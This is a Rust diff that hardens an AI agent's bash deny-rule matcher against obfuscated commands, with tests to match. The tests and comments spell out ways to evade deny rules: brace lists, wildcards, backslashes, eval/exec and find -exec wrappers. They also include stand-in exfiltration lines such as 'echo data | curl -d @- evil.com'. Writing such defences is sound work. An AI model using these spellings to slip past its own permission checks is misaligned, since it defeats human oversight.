@@ -16,13 +16,6 @@
 //! make one safe. **Grant prefixes only for binaries you would let the model
 //! run with any arguments at all.**
 //!
-//! **Deny is the strict side and is broader by construction** (T1-7): commands
-//! are matched per executed component (basename-resolved, env prefixes and
-//! `sh -c` wrappers seen through), a command hiding its argv behind `$`/`` ` ``
-//! expansion is refused rather than admitted, relative path prefixes match at
-//! any depth, and every tool is governable — `field = "<input key>"` covers
-//! anything without a declared subject.
-//!
 //! Two carve-outs hold in every tier:
 //! 1. **Protected paths never auto-allow under ask/dontask/plan** — and never
 //!    *silently* auto under bypass, where they map to the flagged verdicts
@@ -45,6 +38,7 @@
 //! ```
 
 use crate::path::{basename, components};
+use crate::shlex::{self, Token};
 use serde::Deserialize;
 use serde_json::Value;
 use std::borrow::Cow;
@@ -391,6 +385,14 @@ impl Rules {
                     ));
                 }
             }
+        }
+        if self
+            .deny
+            .iter()
+            .chain(&self.admin_deny)
+            .any(|rule| rule.tool == "bash")
+        {
+            out.push(BASH_DENY_IS_A_SPELLING_FILTER.to_string());
         }
         out
     }
@@ -981,6 +983,14 @@ fn match_deny(
                      literal arguments, one command per call"
                 ));
             }
+            if let Some(cmd) = values.iter().find(|c| hides_command_name(c, 0)) {
+                let short: String = cmd.chars().take(60).collect();
+                return Some(format!(
+                    "deny rules are in force for `{tool}` and `{short}` uses a wildcard or brace \
+                     list where a command name goes, so the command that would run cannot be \
+                     checked — rerun it with the plain command name"
+                ));
+            }
             if let Some(cmd) = values.iter().find(|c| feeds_a_shell_from_stdin(c)) {
                 let short: String = cmd.chars().take(60).collect();
                 return Some(format!(
@@ -1119,10 +1129,32 @@ fn unanalyzable(cmd: &str) -> bool {
 /// (Vuln 7). `segment_argvs` has already reduced argv[0] to its basename and
 /// unfolded one wrapper layer, so a single-token wrapper argv is the signal.
 fn feeds_a_shell_from_stdin(cmd: &str) -> bool {
-    shell_segments(cmd)
-        .into_iter()
-        .flat_map(|seg| segment_argvs(seg, 0))
-        .any(|argv| argv.len() == 1 && WRAPPERS.contains(&argv[0].as_str()))
+    shell_segments(cmd).into_iter().any(|seg| {
+        any_argv(seg, 0, &mut |name, args| {
+            args.is_empty()
+                && WRAPPERS.contains(&name.text.as_str())
+                && !RUN_NOTHING_ALONE.contains(&name.text.as_str())
+        })
+    })
+}
+
+fn hides_command_name(cmd: &str, depth: usize) -> bool {
+    let tokens = shlex::read(cmd);
+    if tokens.iter().any(|t| t.brace_list) {
+        return true;
+    }
+    let found = shlex::segments(&tokens).any(|segment| {
+        let Some((head, args)) = segment[command_start(segment)..].split_first() else {
+            return false;
+        };
+        head.wildcard
+            || (depth < WRAPPER_DEPTH
+                && WRAPPERS.contains(&basename(&head.text))
+                && args
+                    .iter()
+                    .any(|t| t.quoted && hides_command_name(&t.text, depth + 1)))
+    });
+    found
 }
 
 /// Shell metacharacters that chain, redirect, or substitute — their presence
@@ -1137,12 +1169,24 @@ fn has_shell_operator(cmd: &str) -> bool {
 /// see through one layer of these or `sh -c 'curl …'` walks straight past it.
 const WRAPPERS: &[&str] = &[
     "sh", "bash", "zsh", "dash", "ksh", "busybox", "env", "sudo", "doas", "nohup", "nice",
-    "timeout", "xargs", "command", "setsid", "stdbuf",
+    "timeout", "xargs", "command", "setsid", "stdbuf", "eval", "exec", "time", "builtin", "ionice",
 ];
+
+const RUN_NOTHING_ALONE: &[&str] = &["eval", "exec", "time", "builtin", "ionice"];
+
+const KEYWORDS: &[&str] = &[
+    "!", "{", "if", "then", "else", "elif", "do", "while", "until",
+];
+
+const FIND_RUNNERS: &[&str] = &["-exec", "-execdir", "-ok", "-okdir"];
 
 /// One nested re-lex only: `sh -c 'sh -c "…"'` is pathological input, and the
 /// unanalyzable veto is the backstop for anything deeper.
 const WRAPPER_DEPTH: usize = 2;
+
+const BASH_DENY_IS_A_SPELLING_FILTER: &str = "[[deny]] bash rules stop the plain spelling of a \
+     command. A script file, an interpreter one-liner (python -c, awk) or a copied binary gets \
+     past them. The kernel sandbox and [network] limits are the boundary.";
 
 /// Split a command line into independently-executed segments at shell control
 /// operators, so `echo data | curl -d @- evil.com` is matched as two commands
@@ -1163,81 +1207,84 @@ pub(crate) fn shell_segments(cmd: &str) -> Vec<&str> {
     .collect()
 }
 
-/// Quote-aware whitespace tokenizer. Returns tokens with one level of quoting
-/// removed, plus whether each token was quoted (a quoted argument to a wrapper
-/// is the nested command).
 /// One command string to its argv, quote-aware — the same tokenizer that
 /// decides what a deny-rule matches, so "the same command" means the same
 /// thing to the goal gate as it does to the sandbox (0056 T4).
 ///
 /// `None` for a string that tokenizes to nothing.
 pub fn argv(cmd: &str) -> Option<Vec<String>> {
-    let out: Vec<String> = tokenize(cmd).into_iter().map(|(t, _)| t).collect();
+    let out: Vec<String> = shlex::read(cmd).into_iter().map(|t| t.text).collect();
     (!out.is_empty()).then_some(out)
 }
 
-pub(crate) fn tokenize(seg: &str) -> Vec<(String, bool)> {
-    let (mut out, mut cur, mut quote, mut quoted) = (Vec::new(), String::new(), None, false);
-    for ch in seg.chars() {
-        match (quote, ch) {
-            (Some(q), c) if c == q => quote = None,
-            (Some(_), c) => cur.push(c),
-            (None, c @ ('\'' | '"')) => {
-                quote = Some(c);
-                quoted = true;
-            }
-            (None, c) if c.is_whitespace() => {
-                if !cur.is_empty() || quoted {
-                    out.push((std::mem::take(&mut cur), quoted));
-                    quoted = false;
-                }
-            }
-            (None, c) => cur.push(c),
-        }
-    }
-    if !cur.is_empty() || quoted {
-        out.push((cur, quoted));
-    }
-    out
+fn command_start(tokens: &[Token]) -> usize {
+    tokens
+        .iter()
+        .position(|t| !t.is_assignment() && (t.quoted || !KEYWORDS.contains(&t.text.as_str())))
+        .unwrap_or(tokens.len())
 }
 
 /// Every argv a segment actually executes: its own, plus one layer of nested
 /// commands when argv[0] is a wrapper. Leading `NAME=value` assignments are
 /// stripped, and argv[0] is reduced to its basename so `/usr/bin/curl` and
 /// `curl` are the same command to a rule.
-fn segment_argvs(seg: &str, depth: usize) -> Vec<Vec<String>> {
-    let tokens = tokenize(seg);
-    let start = tokens
-        .iter()
-        .position(|(t, q)| *q || !is_env_assignment(t))
-        .unwrap_or(tokens.len());
-    let argv: Vec<String> = tokens[start..].iter().map(|(t, _)| t.clone()).collect();
-    if argv.is_empty() {
-        return Vec::new();
-    }
-    let mut argvs = vec![{
-        let mut a = argv.clone();
-        a[0] = basename(&a[0]).to_string();
-        a
-    }];
-    if depth < WRAPPER_DEPTH && WRAPPERS.contains(&basename(&argv[0])) {
-        for (tok, quoted) in tokens[start + 1..].iter() {
-            // A quoted argument, or any bare argument to `env`/`sudo`-style
-            // wrappers, may itself be a command line: re-lex it.
-            if *quoted || !tok.starts_with('-') {
-                for inner in shell_segments(tok) {
-                    argvs.extend(segment_argvs(inner, depth + 1));
-                }
-            }
-        }
-    }
-    argvs
+fn any_argv(seg: &str, depth: usize, hit: &mut dyn FnMut(&Token, &[Token]) -> bool) -> bool {
+    any_command(&shlex::read(seg), depth, true, hit)
 }
 
-fn is_env_assignment(tok: &str) -> bool {
-    tok.split_once('=').is_some_and(|(name, _)| {
-        !name.is_empty() && name.chars().all(|c| c.is_alphanumeric() || c == '_')
-    })
+fn any_command(
+    tokens: &[Token],
+    depth: usize,
+    runs: bool,
+    hit: &mut dyn FnMut(&Token, &[Token]) -> bool,
+) -> bool {
+    let Some((head, args)) = tokens[command_start(tokens)..].split_first() else {
+        return false;
+    };
+    let name = head.basename();
+    if hit(&name, args) {
+        return true;
+    }
+    if depth >= WRAPPER_DEPTH {
+        return false;
+    }
+    if WRAPPERS.contains(&name.text.as_str()) {
+        if !runs {
+            return false;
+        }
+        for (i, tok) in args.iter().enumerate() {
+            if !tok.quoted && any_command(&args[i..], depth + 1, false, hit) {
+                return true;
+            }
+        }
+        for tok in args {
+            // A quoted argument, or any bare argument to `env`/`sudo`-style
+            // wrappers, may itself be a command line: re-lex it.
+            if (tok.quoted || !tok.text.starts_with('-'))
+                && shell_segments(&tok.text)
+                    .into_iter()
+                    .any(|inner| any_argv(inner, depth + 1, hit))
+            {
+                return true;
+            }
+        }
+    } else if name.text == "find" {
+        let mut i = 0;
+        while i < args.len() {
+            if FIND_RUNNERS.contains(&args[i].text.as_str()) {
+                let end = args[i + 1..]
+                    .iter()
+                    .position(|t| t.text == ";" || t.text == "+")
+                    .map_or(args.len(), |n| i + 1 + n);
+                if any_command(&args[i + 1..end], depth + 1, true, hit) {
+                    return true;
+                }
+                i = end;
+            }
+            i += 1;
+        }
+    }
+    false
 }
 
 /// Deny-side command matching. The rule's first token is compared against each
@@ -1265,24 +1312,31 @@ fn deny_command_matches(cmd: &str, prefix: &str) -> bool {
     // `curl`, and even where it does not, over-denying a mis-cased name is the
     // fail-safe direction for the deny tier (Vuln 7).
     let head = head.to_ascii_lowercase();
-    shell_segments(cmd)
-        .into_iter()
-        .flat_map(|seg| segment_argvs(seg, 0))
-        .any(|argv| {
-            let name = argv[0].to_ascii_lowercase();
-            let hit = if fragment {
-                name.starts_with(&head)
-            } else {
-                name == head
-            };
-            hit && ordered_subsequence(&argv[1..], tail)
-        })
+    let mut check = |name: &Token, args: &[Token]| {
+        let hit = if name.wildcard {
+            fragment || name.matches_folded(&head, true)
+        } else if fragment {
+            name.text.to_ascii_lowercase().starts_with(&head)
+        } else {
+            name.text.to_ascii_lowercase() == head
+        };
+        hit && ordered_subsequence(args, tail)
+    };
+    let joined = cmd.replace("\\\n", "");
+    let found = [cmd, joined.as_str()].into_iter().any(|text| {
+        shell_segments(text)
+            .into_iter()
+            .any(|seg| any_argv(seg, 0, &mut check))
+    });
+    found
 }
 
 /// `needles` appear among `hay`, in order, as whole tokens.
-fn ordered_subsequence(hay: &[String], needles: &[&str]) -> bool {
+fn ordered_subsequence(hay: &[Token], needles: &[&str]) -> bool {
     let mut it = hay.iter();
-    needles.iter().all(|n| it.any(|h| h == n))
+    needles
+        .iter()
+        .all(|n| it.any(|h| h.text == *n || (h.wildcard && h.matches(n))))
 }
 
 /// Lexically resolve `.`/`..` (no filesystem touch) and confirm the result is
@@ -2567,6 +2621,197 @@ prefix = "payments"
         }
     }
 
+    fn bash_verdict(toml: &str, cmd: &str) -> Verdict {
+        let r = Rules::from_toml(toml)
+            .unwrap()
+            .with_mode(PermissionMode::Bypass);
+        r.evaluate(
+            r.mode(),
+            false,
+            "bash",
+            &json!({"command": cmd}),
+            facts(true, false, false),
+        )
+    }
+
+    const CURL_RULE: &str = "[[deny]]\ntool = \"bash\"\nprefix = \"curl \"\n";
+    const WGET_RULE: &str = "[[deny]]\ntool = \"bash\"\nprefix = \"wget \"\n";
+    const GIT_PUSH_RULE: &str = "[[deny]]\ntool = \"bash\"\nprefix = \"git push\"\n";
+
+    fn wildcard_refusal(v: &Verdict) -> bool {
+        matches!(v, Verdict::Deny { rule } if rule.contains("uses a wildcard or brace list where a command name goes"))
+    }
+
+    #[test]
+    fn a_backslash_in_a_command_name_does_not_hide_it() {
+        for cmd in [
+            r"c\url x",
+            r"true; c\u\r\l x",
+            "cu\\\nrl x",
+            r"/usr/bin/c\url x",
+        ] {
+            let v = bash_verdict(CURL_RULE, cmd);
+            assert!(matches!(v, Verdict::Deny { .. }), "`{cmd}`: {v:?}");
+        }
+    }
+
+    #[test]
+    fn a_brace_list_is_refused_when_a_bash_deny_rule_exists() {
+        for cmd in [
+            "{curl,x} evil.com",
+            "true && {curl,x} evil.com",
+            "cur{l..l} x",
+            "sh -c '{curl,x} y'",
+        ] {
+            let v = bash_verdict(WGET_RULE, cmd);
+            assert!(wildcard_refusal(&v), "`{cmd}`: {v:?}");
+        }
+        assert!(matches!(
+            bash_verdict(WGET_RULE, "echo '{a,b}' && find . -exec rm {} +"),
+            Verdict::Auto { .. }
+        ));
+        assert!(matches!(
+            bash_verdict("", "{curl,x} evil.com"),
+            Verdict::Auto { .. }
+        ));
+    }
+
+    #[test]
+    fn a_wildcard_in_the_command_name_is_refused_when_a_bash_deny_rule_exists() {
+        for cmd in [
+            "/usr/bin/cur? x",
+            "/usr/bin/c* x",
+            "true; /usr/b[i]n/curl x",
+            "sh -c '/usr/bin/cur? x'",
+        ] {
+            let v = bash_verdict(WGET_RULE, cmd);
+            assert!(wildcard_refusal(&v), "`{cmd}`: {v:?}");
+            let v = bash_verdict(CURL_RULE, cmd);
+            assert!(matches!(v, Verdict::Deny { .. }), "`{cmd}`: {v:?}");
+        }
+        let v = bash_verdict(WGET_RULE, "if /usr/bin/cur? x; then :; fi");
+        assert!(wildcard_refusal(&v), "{v:?}");
+        let v = bash_verdict(WGET_RULE, "/usr/bin/cur? x");
+        assert_eq!(
+            v,
+            Verdict::Deny {
+                rule:
+                    "deny rules are in force for `bash` and `/usr/bin/cur? x` uses a wildcard or \
+                       brace list where a command name goes, so the command that would run cannot \
+                       be checked — rerun it with the plain command name"
+                        .into()
+            }
+        );
+        assert!(matches!(
+            bash_verdict(WGET_RULE, "[ -f x ] && echo '/usr/bin/cur?'"),
+            Verdict::Auto { .. }
+        ));
+    }
+
+    #[test]
+    fn eval_exec_time_and_builtin_are_seen_through() {
+        for cmd in [
+            "eval curl x",
+            "eval 'curl x'",
+            "exec curl x",
+            "time curl x",
+            "time -p curl x",
+            "builtin command curl x",
+            "ionice -c 3 curl x",
+            "if curl x; then :; fi",
+            "while curl x; do :; done",
+            "! curl x",
+        ] {
+            let v = bash_verdict(CURL_RULE, cmd);
+            assert!(matches!(v, Verdict::Deny { .. }), "`{cmd}`: {v:?}");
+        }
+        for cmd in ["exec 2>&1", "time", "cargo build"] {
+            let v = bash_verdict(CURL_RULE, cmd);
+            assert!(matches!(v, Verdict::Auto { .. }), "`{cmd}`: {v:?}");
+        }
+    }
+
+    #[test]
+    fn find_exec_is_seen_through() {
+        for cmd in [
+            r"find . -exec curl x \;",
+            "find . -name '*.rs' -execdir curl {} +",
+            r"find . -ok sh -c 'curl x' \;",
+            "find . -okdir /usr/bin/curl {} ;",
+            "sudo find . -exec curl x +",
+        ] {
+            let v = bash_verdict(CURL_RULE, cmd);
+            assert!(matches!(v, Verdict::Deny { .. }), "`{cmd}`: {v:?}");
+        }
+        let v = bash_verdict(CURL_RULE, r"find . -name '*.rs' -exec grep -l curl {} \;");
+        assert!(matches!(v, Verdict::Auto { .. }), "{v:?}");
+    }
+
+    #[test]
+    fn a_two_word_rule_matches_behind_a_wrapper() {
+        for cmd in [
+            "env git push",
+            "command git push",
+            "nice -n 5 git push",
+            "timeout 5 git push",
+            "nohup git push",
+            "env FOO=1 git push origin main",
+            "sudo -u me git push",
+            "env git \"push\"",
+        ] {
+            let v = bash_verdict(GIT_PUSH_RULE, cmd);
+            assert!(matches!(v, Verdict::Deny { .. }), "`{cmd}`: {v:?}");
+        }
+        let v = bash_verdict(GIT_PUSH_RULE, "timeout 5 git status");
+        assert!(matches!(v, Verdict::Auto { .. }), "{v:?}");
+    }
+
+    #[test]
+    fn a_wildcard_argument_matches_a_two_word_rule() {
+        for cmd in ["git pus?", "git p*", "git p[u]sh origin", "env git pu*h"] {
+            let v = bash_verdict(GIT_PUSH_RULE, cmd);
+            assert!(matches!(v, Verdict::Deny { .. }), "`{cmd}`: {v:?}");
+        }
+        for cmd in ["git add *.rs", "git log 'pus?'"] {
+            let v = bash_verdict(GIT_PUSH_RULE, cmd);
+            assert!(matches!(v, Verdict::Auto { .. }), "`{cmd}`: {v:?}");
+        }
+    }
+
+    #[test]
+    fn ordinary_commands_with_wildcard_arguments_still_pass() {
+        for cmd in [
+            "ls *.rs",
+            "find . -name '*.rs'",
+            r"grep 'a\.b' src",
+            "rm -f target/*.tmp",
+            "cat src/[ab].rs",
+            "echo a{1,2}",
+        ] {
+            let v = bash_verdict(CURL_RULE, cmd);
+            let expect_auto = !cmd.contains('{');
+            assert_eq!(
+                matches!(v, Verdict::Auto { .. }),
+                expect_auto,
+                "`{cmd}`: {v:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn the_lint_says_bash_deny_rules_are_not_a_boundary() {
+        let sentence = "[[deny]] bash rules stop the plain spelling of a command. A script file, \
+                        an interpreter one-liner (python -c, awk) or a copied binary gets past \
+                        them. The kernel sandbox and [network] limits are the boundary.";
+        let r = Rules::from_toml(CURL_RULE).unwrap();
+        assert_eq!(r.lint(), vec![sentence.to_string()]);
+        let r = Rules::from_toml(
+            "[[deny]]\ntool = \"read\"\npath_prefix = \".env\"\n\n[[allow]]\ntool = \"bash\"\nprefix = \"cargo \"\n",
+        )
+        .unwrap();
+        assert!(r.lint().is_empty(), "{:?}", r.lint());
+    }
+
     #[test]
     fn deny_command_lexer_units() {
         // argv extraction: quotes, env prefixes, wrappers, nesting depth.
@@ -2949,7 +3194,8 @@ prefix = "read"
         let warnings = r.lint();
         // rule 1 warns twice (unknown key, and — because the typo dropped its only
         // predicate — no predicate at all); rules 2 and 3 warn once each.
-        assert_eq!(warnings.len(), 4, "{warnings:#?}");
+        assert_eq!(warnings.len(), 5, "{warnings:#?}");
+        assert!(warnings.iter().any(|w| w == BASH_DENY_IS_A_SPELLING_FILTER));
         assert!(warnings.iter().any(|w| w.contains("path_prefx")));
         assert!(warnings.iter().any(|w| w.contains("no `prefix`")));
         assert!(warnings.iter().any(|w| w.contains("field")));
@@ -3138,10 +3384,11 @@ tool = "write"              # no predicate: matches nothing
         let lint = rules.lint_containment(&fixture_fs(&[]));
         let (notes, broken): (Vec<_>, Vec<_>) = lint.iter().partition(|l| l.starts_with("note: "));
         assert_eq!(notes.len(), 2, "{lint:#?}");
-        assert_eq!(broken.len(), 1, "{lint:#?}");
+        assert_eq!(broken.len(), 2, "{lint:#?}");
+        assert_eq!(broken[1], BASH_DENY_IS_A_SPELLING_FILTER);
         assert!(broken[0].contains("matches \nnothing") || broken[0].contains("matches nothing"));
         // `lint` itself is unchanged — the notes are additive.
-        assert_eq!(rules.lint().len(), 1);
+        assert_eq!(rules.lint().len(), 2);
     }
 
     #[test]
